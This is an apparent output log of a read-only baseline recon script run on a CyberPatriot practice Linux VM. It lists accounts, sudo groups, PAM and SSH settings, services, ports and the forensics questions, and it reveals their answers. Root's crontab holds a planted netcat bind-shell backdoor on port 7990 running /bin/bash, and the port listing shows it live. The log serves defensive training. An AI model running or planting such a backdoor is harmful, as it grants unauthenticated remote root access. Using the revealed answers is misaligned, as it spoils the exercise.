@@ -1,0 +1,770 @@
+script:    20261211_210218_143864_fq1-plus-recon_d510e62403deb3e48b9650807543f5bf.sh
+timestamp: 2026-12-11T21:05:53Z
+host:      debian
+user:      root
+---
+
+===== WHICH DATE =====
+root runner PATH: /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+which date (runner): /usr/bin/date
+which date (pparker login shell): /usr/bin/date
+tools present: file=/usr/bin/file readelf=/usr/bin/readelf
+
+===== EVERY "date" ON COMMON PATHS =====
+
+--- /usr/bin/date ---
+mode=755 owner=root:root size=121904 mtime=2022-09-20 15:27:27.000000000 +0000
+/usr/bin/date: ELF 64-bit LSB pie executable, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]=c89b11207f6479603b0d49bf291c092c2b719293, for GNU/Linux 3.2.0, stripped
+  GNU                  0x00000014	NT_GNU_BUILD_ID (unique build ID bitstring)
+    Build ID: c89b11207f6479603b0d49bf291c092c2b719293
+od-parsed BuildID: c89b11207f6479603b0d49bf291c092c2b719293
+dpkg owner: none (not from a package)
+
+(/bin/date is the same file as /usr/bin/date)
+
+===== PACKAGE INTEGRITY OF coreutils date =====
+coreutils 9.1-1
+dpkg --verify: /usr/bin/date matches package checksum (no output = unchanged)
+
+Read-only Q1 check complete. Nothing was changed.
+
+
+########## BASELINE RECON (read-only, passwords redacted) ##########
+CyberPatriot baseline recon. READ-ONLY: this script changes nothing on the VM.
+
+===== HOST =====
+time (UTC): 2026-12-11 21:05:54
+host: debian   user: root   root: yes
+PRETTY_NAME="Debian GNU/Linux 12 (bookworm)"
+VERSION_ID="12"
+kernel: 6.1.0-9-amd64
+
+===== README AND FORENSICS FILES =====
+
+--- /home/pparker/Desktop/Forensics Question 1.txt ---
+Instructions:
+
+1) Type the answer to the question in place of <Type Answer Here>
+
+2) Save the file (you will not receive credit until the file is saved)
+
+Example question (not scored):
+
+What was the name of the Lone Ranger's horse?
+
+ANSWER: <Type Answer Here>
+
+After correctly answering the question, the example question would look like:
+
+What was the name of the Lone Ranger's horse?
+
+ANSWER: Silver
+
+If the question has more than one answer, place each answer on a separate line,
+for example:
+
+What was the name of the Lone Ranger's horse?
+
+ANSWER: Silver
+ANSWER: Dusty
+
+Remember to save the file after answering. The scored question appears below.
+
+===============================================================================
+
+When a program is compiled in Linux, it gets assigned a unique string called
+a "Build ID" that works like a fingerprint. Two copies of the exact same
+program will share the same Build ID. If one line of code is changed and
+the program is recompiled, the Build ID will be completely different.
+
+You can use the "file" or "readelf -n" commands to view information about a
+program, including its Build ID. This is the output of the command
+"file /usr/bin/ls":
+
+/usr/bin/ls: ELF 64-bit LSB pie executable, x86-64, version 1 (SYSV), 
+dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, 
+BuildID[sha1]=15dfff3239aa7c3b16a71e6b2e3b6e4009dab998, for GNU/Linux 3.2.0, stripped
+
+What is the Build ID of the "date" binary?
+
+( HINT: This may change if the system is updated. Be sure to answer this question
+before updating. )
+
+( HINT: Run "which date" to locate the path of the "date" binary. )
+
+( EXAMPLE: 15dfff3239aa7c3b16a71e6b2e3b6e4009dab998 )
+
+ANSWER: <Type Answer Here>
+
+--- /home/pparker/Desktop/Forensics Question 2.txt ---
+Instructions:
+
+1) Type the answer to the question in place of <Type Answer Here>
+
+2) Save the file (you will not receive credit until the file is saved)
+
+Example question (not scored):
+
+What was the name of the Lone Ranger's horse?
+
+ANSWER: <Type Answer Here>
+
+After correctly answering the question, the example question would look like:
+
+What was the name of the Lone Ranger's horse?
+
+ANSWER: Silver
+
+If the question has more than one answer, place each answer on a separate line,
+for example:
+
+What was the name of the Lone Ranger's horse?
+
+ANSWER: Silver
+ANSWER: Dusty
+
+Remember to save the file after answering. The scored question appears below.
+
+===============================================================================
+
+There is a netcat backdoor listening on this computer. You suspect it is started
+via cron because when trying to kill it, it restarts itself every minute.
+
+What port number does the netcat backdoor listen on?
+
+( EXAMPLE: 1234 )
+
+ANSWER: <Type Answer Here>
+
+--- /home/pparker/Desktop/README.desktop ---
+[Desktop Entry]
+Name=CyberPatriot README
+Type=Application
+Exec=xdg-open "https://www.uscyberpatriot.org/competition/scenario/vgljl92s261s8jf6/"
+Icon=/opt/CyberPatriot/icon.png
+
+Other files that look like a README or forensics question:
+/home/pparker/Desktop/Forensics Question 2.txt
+/home/pparker/Desktop/Forensics Question 1.txt
+/opt/CyberPatriot/readme.html
+/opt/CyberPatriot/README.desktop
+
+===== USERS =====
+UID 0 and regular users (UID >= 1000):
+  root                 uid=0      gid=0      home=/root                    shell=/bin/bash
+  pparker              uid=1001   gid=1001   home=/home/pparker            shell=/bin/bash
+  vfontaine            uid=1002   gid=1002   home=/home/vfontaine          shell=/bin/bash
+  ekillmonger          uid=1003   gid=1003   home=/home/ekillmonger        shell=/bin/bash
+  sstrange             uid=1004   gid=1004   home=/home/sstrange           shell=/bin/bash
+  cdanvers             uid=1005   gid=1005   home=/home/cdanvers           shell=/bin/bash
+  ssummers             uid=1006   gid=1006   home=/home/ssummers           shell=/bin/bash
+  kwagner              uid=1007   gid=1007   home=/home/kwagner            shell=/bin/bash
+  rlebeau              uid=1008   gid=1008   home=/home/rlebeau            shell=/bin/bash
+  tstark               uid=1009   gid=1009   home=/home/tstark             shell=/bin/bash
+  swilson              uid=1010   gid=1010   home=/home/swilson            shell=/bin/bash
+  bbanner              uid=1011   gid=1011   home=/home/bbanner            shell=/bin/bash
+  ppotts               uid=1012   gid=1012   home=/home/ppotts             shell=/bin/bash
+  slang                uid=1013   gid=1013   home=/home/slang              shell=/bin/bash
+  rrichards            uid=1014   gid=1014   home=/home/rrichards          shell=/bin/bash
+  cxavier              uid=1015   gid=1015   home=/home/cxavier            shell=/bin/bash
+  hmccoy               uid=1016   gid=1016   home=/home/hmccoy             shell=/bin/bash
+  hhogan               uid=1017   gid=1017   home=/home/hhogan             shell=/bin/bash
+  clang                uid=1018   gid=1018   home=/home/clang              shell=/bin/bash
+  nfury                uid=1019   gid=1019   home=/home/nfury              shell=/bin/bash
+  elensherr            uid=1020   gid=1020   home=/home/elensherr          shell=/bin/bash
+  jstorm               uid=1021   gid=1021   home=/home/jstorm             shell=/bin/bash
+  sstorm               uid=1022   gid=1022   home=/home/sstorm             shell=/bin/bash
+
+Every account that can log in (shell is not nologin or false):
+  root  /bin/bash
+  sync  /bin/sync
+  pparker  /bin/bash
+  vfontaine  /bin/bash
+  ekillmonger  /bin/bash
+  sstrange  /bin/bash
+  cdanvers  /bin/bash
+  ssummers  /bin/bash
+  kwagner  /bin/bash
+  rlebeau  /bin/bash
+  tstark  /bin/bash
+  swilson  /bin/bash
+  bbanner  /bin/bash
+  ppotts  /bin/bash
+  slang  /bin/bash
+  rrichards  /bin/bash
+  cxavier  /bin/bash
+  hmccoy  /bin/bash
+  hhogan  /bin/bash
+  clang  /bin/bash
+  nfury  /bin/bash
+  elensherr  /bin/bash
+  jstorm  /bin/bash
+  sstorm  /bin/bash
+
+===== ADMIN-LIKE GROUPS =====
+sudo:x:27:pparker,tstark,ppotts,slang,rrichards,cxavier,hhogan,nfury,elensherr
+adm:x:4:pparker,tstark,ppotts,slang,rrichards,cxavier,hhogan,nfury,elensherr
+lpadmin:x:111:pparker,tstark,ppotts,slang,rrichards,cxavier,hhogan,nfury,elensherr
+shadow:x:42:
+
+===== PASSWORD STATUS (no hashes are printed) =====
+name status(L=locked NP=no password P=has password) last-change min max warn inactive
+root NP 2026-09-29 0 99999 7 -1
+daemon L 2026-09-29 0 99999 7 -1
+bin L 2026-09-29 0 99999 7 -1
+sys L 2026-09-29 0 99999 7 -1
+sync L 2026-09-29 0 99999 7 -1
+games L 2026-09-29 0 99999 7 -1
+man L 2026-09-29 0 99999 7 -1
+lp L 2026-09-29 0 99999 7 -1
+mail L 2026-09-29 0 99999 7 -1
+news L 2026-09-29 0 99999 7 -1
+uucp L 2026-09-29 0 99999 7 -1
+proxy L 2026-09-29 0 99999 7 -1
+www-data L 2026-09-29 0 99999 7 -1
+backup L 2026-09-29 0 99999 7 -1
+list L 2026-09-29 0 99999 7 -1
+irc L 2026-09-29 0 99999 7 -1
+_apt L 2026-09-29 0 99999 7 -1
+nobody L 2026-09-29 0 99999 7 -1
+systemd-network L 2026-09-29 -1 -1 -1 -1
+systemd-timesync L 2026-09-29 -1 -1 -1 -1
+messagebus L 2026-09-29 -1 -1 -1 -1
+usbmux L 2026-09-29 -1 -1 -1 -1
+dnsmasq L 2026-09-29 -1 -1 -1 -1
+avahi L 2026-09-29 -1 -1 -1 -1
+speech-dispatcher L 2026-09-29 -1 -1 -1 -1
+pulse L 2026-09-29 -1 -1 -1 -1
+saned L 2026-09-29 -1 -1 -1 -1
+polkitd L 2026-09-29 -1 -1 -1 -1
+rtkit L 2026-09-29 -1 -1 -1 -1
+colord L 2026-09-29 -1 -1 -1 -1
+pparker P 2026-11-07 0 99999 7 -1
+vfontaine P 2026-11-07 0 99999 7 -1
+ekillmonger P 2026-11-07 0 99999 7 -1
+sstrange P 2026-11-07 0 99999 7 -1
+cdanvers P 2026-11-07 0 99999 7 -1
+ssummers P 2026-11-07 0 99999 7 -1
+kwagner P 2026-11-07 0 99999 7 -1
+rlebeau P 2026-11-07 0 99999 7 -1
+tstark P 2026-11-07 0 99999 7 -1
+swilson P 2026-11-07 0 99999 7 -1
+bbanner P 2026-11-07 0 99999 7 -1
+ppotts P 2026-11-07 0 99999 7 -1
+slang P 2026-11-07 0 99999 7 -1
+rrichards P 2026-11-07 0 99999 7 -1
+cxavier P 2026-11-07 0 99999 7 -1
+hmccoy P 2026-11-07 0 99999 7 -1
+hhogan P 2026-11-07 0 99999 7 -1
+clang P 2026-11-07 0 99999 7 -1
+nfury P 2026-11-07 0 99999 7 -1
+elensherr P 2026-11-07 0 99999 7 -1
+jstorm P 2026-11-07 0 99999 7 -1
+sstorm P 2026-11-07 0 99999 7 -1
+tss L 2026-11-07 -1 -1 -1 -1
+Debian-gdm L 2026-11-07 -1 -1 -1 -1
+sshd L 2026-11-07 -1 -1 -1 -1
+postfix L 2026-11-07 -1 -1 -1 -1
+
+===== SUDO RULES =====
+  /etc/sudoers:Defaults	env_reset
+  /etc/sudoers:Defaults	mail_badpass
+  /etc/sudoers:Defaults	secure_path="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+  /etc/sudoers:Defaults	use_pty
+  /etc/sudoers:root	ALL=(ALL:ALL) ALL
+  /etc/sudoers:%sudo	ALL=(ALL:ALL) ALL
+  /etc/sudoers:@includedir /etc/sudoers.d
+
+Lines that skip the password prompt:
+
+===== RECENT LOGINS, GUEST AND AUTOLOGIN SETTINGS =====
+pparker  :0           :0               Fri Dec 11 20:48   still logged in
+reboot   system boot  6.1.0-9-amd64    Fri Dec 11 20:47   still running
+
+wtmp begins Sat Nov  7 21:52:13 2026
+
+Guest and automatic login settings:
+/etc/gdm3/daemon.conf:AutomaticLoginEnable = true
+/etc/gdm3/daemon.conf:AutomaticLogin = pparker
+
+===== PASSWORD POLICY (login.defs, PAM) =====
+PASS_MAX_DAYS	99999
+PASS_MIN_DAYS	0
+PASS_WARN_AGE	7
+LOGIN_RETRIES		5
+ENCRYPT_METHOD SHA512
+--- /etc/pam.d/common-password ---
+password	[success=1 default=ignore]	pam_unix.so obscure yescrypt
+password	requisite			pam_deny.so
+password	required			pam_permit.so
+password	optional	pam_gnome_keyring.so 
+--- /etc/pam.d/common-auth ---
+auth	[success=1 default=ignore]	pam_unix.so nullok
+auth	requisite			pam_deny.so
+auth	required			pam_permit.so
+--- /etc/pam.d/common-account ---
+account	[success=1 new_authtok_reqd=done default=ignore]	pam_unix.so 
+account	requisite			pam_deny.so
+account	required			pam_permit.so
+--- /etc/security/pwquality.conf ---
+
+===== SSH SERVER SETTINGS =====
+port 22
+usepam yes
+maxauthtries 6
+permitrootlogin without-password
+pubkeyauthentication yes
+passwordauthentication yes
+x11forwarding yes
+permitemptypasswords no
+
+===== FIREWALL =====
+(ufw is not installed)
+
+===== LISTENING PORTS =====
+Netid State  Recv-Q Send-Q Local Address:Port  Peer Address:PortProcess                                
+udp   UNCONN 0      0        224.0.0.251:5353       0.0.0.0:*    users:(("chromium",pid=2584,fd=145))  
+udp   UNCONN 0      0            0.0.0.0:5353       0.0.0.0:*    users:(("avahi-daemon",pid=627,fd=12))
+udp   UNCONN 0      0            0.0.0.0:35274      0.0.0.0:*    users:(("avahi-daemon",pid=627,fd=14))
+udp   UNCONN 0      0            0.0.0.0:631        0.0.0.0:*    users:(("cups-browsed",pid=1004,fd=7))
+udp   UNCONN 0      0               [::]:50409         [::]:*    users:(("avahi-daemon",pid=627,fd=15))
+udp   UNCONN 0      0               [::]:5353          [::]:*    users:(("avahi-daemon",pid=627,fd=13))
+udp   UNCONN 0      0                  *:177              *:*    users:(("gdm3",pid=900,fd=9))         
+tcp   LISTEN 0      10           0.0.0.0:7990       0.0.0.0:*    users:(("ncat",pid=2022,fd=3))        
+tcp   LISTEN 0      100          0.0.0.0:25         0.0.0.0:*    users:(("master",pid=1419,fd=13))     
+tcp   LISTEN 0      128          0.0.0.0:22         0.0.0.0:*    users:(("sshd",pid=830,fd=3))         
+tcp   LISTEN 0      128        127.0.0.1:631        0.0.0.0:*    users:(("cupsd",pid=868,fd=7))        
+tcp   LISTEN 0      128            [::1]:631           [::]:*    users:(("cupsd",pid=868,fd=6))        
+tcp   LISTEN 0      100             [::]:25            [::]:*    users:(("master",pid=1419,fd=14))     
+tcp   LISTEN 0      128             [::]:22            [::]:*    users:(("sshd",pid=830,fd=4))         
+
+===== SERVICES =====
+Running services:
+  accounts-daemon.service
+  avahi-daemon.service
+  ccsclient.service
+  cron.service
+  cups-browsed.service
+  cups.service
+  dbus.service
+  gdm.service
+  ModemManager.service
+  NetworkManager.service
+  open-vm-tools.service
+  polkit.service
+  postfix@-.service
+  power-profiles-daemon.service
+  rtkit-daemon.service
+  ssh.service
+  switcheroo-control.service
+  systemd-journald.service
+  systemd-logind.service
+  systemd-timesyncd.service
+  systemd-udevd.service
+  udisks2.service
+  upower.service
+  user@1001.service
+  vgauth.service
+  wpa_supplicant.service
+
+Enabled at boot:
+  accounts-daemon.service
+  anacron.service
+  apparmor.service
+  avahi-daemon.service
+  bluetooth.service
+  ccsclient.service
+  console-setup.service
+  cron.service
+  cups-browsed.service
+  cups.service
+  e2scrub_reap.service
+  getty@.service
+  keyboard-setup.service
+  ModemManager.service
+  networking.service
+  NetworkManager-dispatcher.service
+  NetworkManager-wait-online.service
+  NetworkManager.service
+  open-vm-tools.service
+  postfix.service
+  power-profiles-daemon.service
+  ssh.service
+  switcheroo-control.service
+  systemd-pstore.service
+  systemd-timesyncd.service
+  udisks2.service
+  vgauth.service
+  wpa_supplicant.service
+
+===== PACKAGES AND SNAPS =====
+Packages that deserve a look:
+  aircrack-ng
+  avahi-daemon
+  cups
+  ncat
+  netcat-traditional
+  openssh-server
+  postfix
+
+Most recent package installs:
+
+===== UPDATES =====
+Packages that a real upgrade would change (simulation only): 0
+
+Automatic update settings:
+
+Package sources:
+  /etc/apt/sources.list:deb [check-valid-until=no] https://snapshot.debian.org/archive/debian/20230611/ bookworm main contrib non-free non-free-firmware
+
+===== SCHEDULED TASKS AND STARTUP ITEMS =====
+/etc/crontab:
+  SHELL=/bin/sh
+  PATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin
+  17 *	* * *	root	cd / && run-parts --report /etc/cron.hourly
+  25 6	* * *	root	test -x /usr/sbin/anacron || { cd / && run-parts --report /etc/cron.daily; }
+  47 6	* * 7	root	test -x /usr/sbin/anacron || { cd / && run-parts --report /etc/cron.weekly; }
+  52 6	1 * *	root	test -x /usr/sbin/anacron || { cd / && run-parts --report /etc/cron.monthly; }
+
+Files in the cron folders:
+  /etc/cron.d/.placeholder
+  /etc/cron.d/anacron
+  /etc/cron.d/e2scrub_all
+  /etc/cron.hourly/.placeholder
+  /etc/cron.daily/dpkg
+  /etc/cron.daily/logrotate
+  /etc/cron.daily/.placeholder
+  /etc/cron.daily/man-db
+  /etc/cron.daily/apt-compat
+  /etc/cron.daily/0anacron
+  /etc/cron.daily/plocate
+  /etc/cron.weekly/.placeholder
+  /etc/cron.weekly/man-db
+  /etc/cron.weekly/0anacron
+  /etc/cron.monthly/.placeholder
+  /etc/cron.monthly/0anacron
+
+  [crontab root] # Edit this file to introduce tasks to be run by cron.
+  [crontab root] # 
+  [crontab root] # Each task to run has to be defined through a single line
+  [crontab root] # indicating with different fields when the task will be run
+  [crontab root] # and what command to run for the task
+  [crontab root] # 
+  [crontab root] # To define the time you can provide concrete values for
+  [crontab root] # minute (m), hour (h), day of month (dom), month (mon),
+  [crontab root] # and day of week (dow) or use '*' in these fields (for 'any').
+  [crontab root] # 
+  [crontab root] # Notice that tasks will be started based on the cron's system
+  [crontab root] # daemon's notion of time and timezones.
+  [crontab root] # 
+  [crontab root] # Output of the crontab jobs (including errors) is sent through
+  [crontab root] # email to the user the crontab file belongs to (unless redirected).
+  [crontab root] # 
+  [crontab root] # For example, you can run a backup of all your user accounts
+  [crontab root] # at 5 a.m every week with:
+  [crontab root] # 0 5 * * 1 tar -zcf /var/backups/home.tgz /home/
+  [crontab root] # 
+  [crontab root] # For more information see the manual pages of crontab(5) and cron(8)
+  [crontab root] # 
+  [crontab root] # m h  dom mon dow   command
+  [crontab root] 
+  [crontab root] * * * * * /usr/bin/ncat -4 -lk -p 7990 -e /bin/bash >/dev/null 2>&1
+
+systemd timers:
+  Fri 2026-12-11 21:28:05 UTC 22min left    Sat 2026-11-07 11:14:34 UTC 1 month 3 days ago apt-daily-upgrade.timer      apt-daily-upgrade.service
+  Fri 2026-12-11 21:33:45 UTC 27min left    Fri 2026-12-11 20:48:22 UTC 17min ago          anacron.timer                anacron.service
+  Fri 2026-12-11 22:01:35 UTC 55min left    Sat 2026-11-07 10:14:18 UTC 1 month 4 days ago fstrim.timer                 fstrim.service
+  Fri 2026-12-11 22:54:30 UTC 1h 48min left Sat 2026-11-07 09:19:26 UTC 1 month 4 days ago man-db.timer                 man-db.service
+  Sat 2026-12-12 00:00:00 UTC 2h 54min left -                           -                  dpkg-db-backup.timer         dpkg-db-backup.service
+  Sat 2026-12-12 00:00:00 UTC 2h 54min left Fri 2026-12-11 20:46:58 UTC 19min ago          logrotate.timer              logrotate.service
+  Sat 2026-12-12 03:01:56 UTC 5h 55min left Sat 2026-11-07 11:14:34 UTC 1 month 3 days ago plocate-updatedb.timer       plocate-updatedb.service
+  Sat 2026-12-12 08:20:01 UTC 11h left      Sat 2026-11-07 11:59:14 UTC 1 month 3 days ago apt-daily.timer              apt-daily.service
+  Sat 2026-12-12 21:01:37 UTC 23h left      Fri 2026-12-11 21:01:37 UTC 4min 20s ago       systemd-tmpfiles-clean.timer systemd-tmpfiles-clean.service
+  Sun 2026-12-13 03:10:09 UTC 1 day 6h left Fri 2026-12-11 20:47:08 UTC 18min ago          e2scrub_all.timer            e2scrub_all.service
+
+/etc/rc.local:
+
+Autostart entries:
+  /etc/xdg/autostart/gnome-keyring-pkcs11.desktop
+  /etc/xdg/autostart/xdg-user-dirs.desktop
+  /etc/xdg/autostart/gnome-keyring-ssh.desktop
+  /etc/xdg/autostart/mate-screensaver.desktop
+  /etc/xdg/autostart/vmware-user.desktop
+  /etc/xdg/autostart/gnome-keyring-secrets.desktop
+  /etc/xdg/autostart/nm-applet.desktop
+  /etc/xdg/autostart/org.gnome.Evolution-alarm-notify.desktop
+  /etc/xdg/autostart/org.gnome.SettingsDaemon.A11ySettings.desktop
+  /etc/xdg/autostart/org.gnome.SettingsDaemon.XSettings.desktop
+  /etc/xdg/autostart/print-applet.desktop
+  /etc/xdg/autostart/org.gnome.SettingsDaemon.Rfkill.desktop
+  /etc/xdg/autostart/at-spi-dbus-bus.desktop
+  /etc/xdg/autostart/mate-power-manager.desktop
+  /etc/xdg/autostart/org.gnome.SettingsDaemon.Housekeeping.desktop
+  /etc/xdg/autostart/org.gnome.SettingsDaemon.Wwan.desktop
+  /etc/xdg/autostart/polkit-mate-authentication-agent-1.desktop
+  /etc/xdg/autostart/im-launch.desktop
+  /etc/xdg/autostart/org.gnome.SettingsDaemon.Color.desktop
+  /etc/xdg/autostart/org.gnome.SettingsDaemon.Sound.desktop
+  /etc/xdg/autostart/org.gnome.SettingsDaemon.Wacom.desktop
+  /etc/xdg/autostart/mate-volume-control-status-icon.desktop
+  /etc/xdg/autostart/org.gnome.SettingsDaemon.ScreensaverProxy.desktop
+  /etc/xdg/autostart/mate-settings-daemon.desktop
+  /etc/xdg/autostart/org.gnome.SettingsDaemon.Sharing.desktop
+  /etc/xdg/autostart/xdg-user-dirs-kde.desktop
+  /etc/xdg/autostart/orca-autostart.desktop
+  /etc/xdg/autostart/gnome-shell-overrides-migration.desktop
+  /etc/xdg/autostart/pulseaudio.desktop
+  /etc/xdg/autostart/org.gnome.SettingsDaemon.Power.desktop
+  /etc/xdg/autostart/org.gnome.SettingsDaemon.Datetime.desktop
+  /etc/xdg/autostart/org.gnome.SettingsDaemon.Keyboard.desktop
+  /etc/xdg/autostart/org.gnome.SettingsDaemon.UsbProtection.desktop
+  /etc/xdg/autostart/org.gnome.SettingsDaemon.MediaKeys.desktop
+  /etc/xdg/autostart/org.gnome.SettingsDaemon.Smartcard.desktop
+  /etc/xdg/autostart/org.gnome.SettingsDaemon.PrintNotifications.desktop
+
+===== PROCESSES (first 150) =====
+USER         PID    PPID COMMAND
+root           1       0 systemd
+root           2       0 kthreadd
+root           3       2 rcu_gp
+root           4       2 rcu_par_gp
+root           5       2 slub_flushwq
+root           6       2 netns
+root           8       2 kworker/0:0H-events_highpri
+root          10       2 mm_percpu_wq
+root          11       2 rcu_tasks_kthread
+root          12       2 rcu_tasks_rude_kthread
+root          13       2 rcu_tasks_trace_kthread
+root          14       2 ksoftirqd/0
+root          15       2 rcu_preempt
+root          16       2 migration/0
+root          18       2 cpuhp/0
+root          19       2 cpuhp/1
+root          20       2 migration/1
+root          21       2 ksoftirqd/1
+root          26       2 kdevtmpfs
+root          27       2 inet_frag_wq
+root          28       2 kauditd
+root          29       2 kworker/0:2-rcu_par_gp
+root          30       2 khungtaskd
+root          31       2 oom_reaper
+root          33       2 writeback
+root          34       2 kcompactd0
+root          35       2 ksmd
+root          38       2 khugepaged
+root          39       2 kintegrityd
+root          40       2 kblockd
+root          41       2 blkcg_punt_bio
+root          42       2 tpm_dev_wq
+root          43       2 edac-poller
+root          44       2 devfreq_wq
+root          45       2 kworker/0:1H-kblockd
+root          46       2 kswapd0
+root          53       2 kthrotld
+root          55       2 irq/24-pciehp
+root          56       2 irq/25-pciehp
+root          57       2 irq/26-pciehp
+root          58       2 irq/27-pciehp
+root          59       2 irq/28-pciehp
+root          60       2 irq/29-pciehp
+root          61       2 irq/30-pciehp
+root          62       2 irq/31-pciehp
+root          63       2 irq/32-pciehp
+root          64       2 irq/33-pciehp
+root          65       2 irq/34-pciehp
+root          66       2 irq/35-pciehp
+root          67       2 irq/36-pciehp
+root          68       2 irq/37-pciehp
+root          69       2 irq/38-pciehp
+root          70       2 irq/39-pciehp
+root          71       2 irq/40-pciehp
+root          72       2 irq/41-pciehp
+root          73       2 irq/42-pciehp
+root          74       2 irq/43-pciehp
+root          75       2 irq/44-pciehp
+root          76       2 irq/45-pciehp
+root          77       2 irq/46-pciehp
+root          78       2 irq/47-pciehp
+root          79       2 irq/48-pciehp
+root          80       2 irq/49-pciehp
+root          81       2 irq/50-pciehp
+root          82       2 irq/51-pciehp
+root          83       2 irq/52-pciehp
+root          84       2 irq/53-pciehp
+root          85       2 irq/54-pciehp
+root          86       2 irq/55-pciehp
+root          87       2 acpi_thermal_pm
+root          88       2 xenbus_probe
+root          89       2 mld
+root          90       2 kworker/1:1H-kblockd
+root          91       2 ipv6_addrconf
+root          96       2 kstrp
+root         101       2 zswap-shrink
+root         102       2 kworker/u257:0
+root         168       2 mpt_poll_0
+root         169       2 mpt/0
+root         171       2 ata_sff
+root         173       2 scsi_eh_0
+root         175       2 scsi_tmf_0
+root         176       2 scsi_eh_1
+root         177       2 scsi_tmf_1
+root         179       2 scsi_eh_2
+root         180       2 scsi_tmf_2
+root         181       2 scsi_eh_3
+root         182       2 scsi_tmf_3
+root         183       2 scsi_eh_4
+root         184       2 scsi_tmf_4
+root         185       2 scsi_eh_5
+root         186       2 scsi_tmf_5
+root         187       2 scsi_eh_6
+root         188       2 scsi_tmf_6
+root         189       2 scsi_eh_7
+root         190       2 scsi_tmf_7
+root         191       2 scsi_eh_8
+root         192       2 scsi_tmf_8
+root         193       2 scsi_eh_9
+root         194       2 scsi_tmf_9
+root         195       2 scsi_eh_10
+root         196       2 scsi_tmf_10
+root         197       2 scsi_eh_11
+root         198       2 scsi_tmf_11
+root         199       2 scsi_eh_12
+root         200       2 scsi_tmf_12
+root         201       2 scsi_eh_13
+root         202       2 scsi_tmf_13
+root         203       2 scsi_eh_14
+root         204       2 scsi_tmf_14
+root         205       2 scsi_eh_15
+root         206       2 scsi_tmf_15
+root         207       2 scsi_eh_16
+root         208       2 scsi_tmf_16
+root         209       2 scsi_eh_17
+root         210       2 scsi_tmf_17
+root         211       2 scsi_eh_18
+root         212       2 scsi_tmf_18
+root         213       2 scsi_eh_19
+root         214       2 scsi_tmf_19
+root         215       2 scsi_eh_20
+root         216       2 scsi_tmf_20
+root         217       2 scsi_eh_21
+root         218       2 scsi_tmf_21
+root         219       2 scsi_eh_22
+root         220       2 scsi_tmf_22
+root         221       2 scsi_eh_23
+root         222       2 scsi_tmf_23
+root         223       2 scsi_eh_24
+root         224       2 scsi_tmf_24
+root         225       2 scsi_eh_25
+root         226       2 scsi_tmf_25
+root         227       2 scsi_eh_26
+root         228       2 scsi_tmf_26
+root         229       2 scsi_eh_27
+root         230       2 scsi_tmf_27
+root         231       2 scsi_eh_28
+root         232       2 scsi_tmf_28
+root         233       2 scsi_eh_29
+root         234       2 scsi_tmf_29
+root         235       2 scsi_eh_30
+root         236       2 scsi_tmf_30
+root         237       2 scsi_eh_31
+root         238       2 scsi_tmf_31
+root         264       2 kworker/u256:29-events_unbound
+root         265       2 kworker/u256:30-events_unbound
+root         269       2 scsi_eh_32
+root         270       2 scsi_tmf_32
+root         271       2 irq/16-vmwgfx
+
+===== AUDIO AND VIDEO FILES =====
+/home/bbanner/Music/Great Composers - Strauss (Disc A)/02 - Also sprach Zarathustra, Op. 30 - Of the Backworldsmen.ogg
+/home/bbanner/Music/Great Composers - Strauss (Disc A)/04 - Also sprach Zarathustra, Op. 30 - Of Joys and Passions.ogg
+/home/bbanner/Music/Great Composers - Strauss (Disc A)/08 - Also sprach Zarathustra, Op. 30 - The Dance-Song.ogg
+/home/bbanner/Music/Great Composers - Strauss (Disc A)/09 - Also sprach Zarathustra, Op. 30 - Song of the Night Wanderer.ogg
+/home/bbanner/Music/Great Composers - Strauss (Disc A)/11 - Till Eulenspiegels lustige Streiche, Op. 28.ogg
+/home/bbanner/Music/Great Composers - Strauss (Disc A)/05 - Also sprach Zarathustra, Op. 30 - The Song of the Grave.ogg
+/home/bbanner/Music/Great Composers - Strauss (Disc A)/06 - Also sprach Zarathustra, Op. 30 - Of Science.ogg
+/home/bbanner/Music/Great Composers - Strauss (Disc A)/10 - Don Juan, Op. 20.ogg
+/home/bbanner/Music/Great Composers - Strauss (Disc A)/03 - Also sprach Zarathustra, Op. 30 - Of the Great Longing.ogg
+/home/bbanner/Music/Great Composers - Strauss (Disc A)/01 - Also sprach Zarathustra, Op. 30 - Introduction.ogg
+/home/bbanner/Music/Great Composers - Strauss (Disc A)/07 - Also sprach Zarathustra, Op. 30 - The Convalescent.ogg
+/opt/CyberPatriot/siren.wav
+/opt/CyberPatriot/gong.wav
+/opt/CyberPatriot/gain.wav
+/opt/CyberPatriot/horn.wav
+/opt/CyberPatriot/alarm.wav
+
+===== SETUID FILES =====
+/usr/sbin/pppd
+/usr/bin/mount
+/usr/bin/pkexec
+/usr/bin/umount
+/usr/bin/gpasswd
+/usr/bin/chfn
+/usr/bin/newgrp
+/usr/bin/su
+/usr/bin/sudo
+/usr/bin/passwd
+/usr/bin/ntfs-3g
+/usr/bin/vmware-user-suid-wrapper
+/usr/bin/chsh
+/usr/bin/fusermount3
+/usr/lib/chromium/chrome-sandbox
+/usr/lib/openssh/ssh-keysign
+/usr/lib/xorg/Xorg.wrap
+/usr/lib/polkit-1/polkit-agent-helper-1
+/usr/lib/dbus-1.0/dbus-daemon-launch-helper
+
+===== WORLD-WRITABLE FILES (first 60) =====
+/etc/postfix/main.cf
+
+===== PERMISSIONS OF KEY FILES =====
+644 root:root /etc/passwd
+640 root:shadow /etc/shadow
+644 root:root /etc/group
+640 root:shadow /etc/gshadow
+440 root:root /etc/sudoers
+644 root:root /etc/ssh/sshd_config
+644 root:root /etc/login.defs
+
+===== NETWORK AND KERNEL SETTINGS =====
+/etc/hosts:
+  127.0.0.1	localhost
+  127.0.1.1	debian
+  ::1     localhost ip6-localhost ip6-loopback
+  ff02::1 ip6-allnodes
+  ff02::2 ip6-allrouters
+
+  net.ipv4.ip_forward = 0
+  net.ipv4.tcp_syncookies = 0
+  kernel.randomize_va_space = 2
+  net.ipv4.conf.all.accept_source_route = 0
+  net.ipv4.conf.all.send_redirects = 1
+  net.ipv4.icmp_echo_ignore_broadcasts = 1
+
+===== HOME DIRECTORY CONTENTS =====
+/home/bbanner: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+/home/cdanvers: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
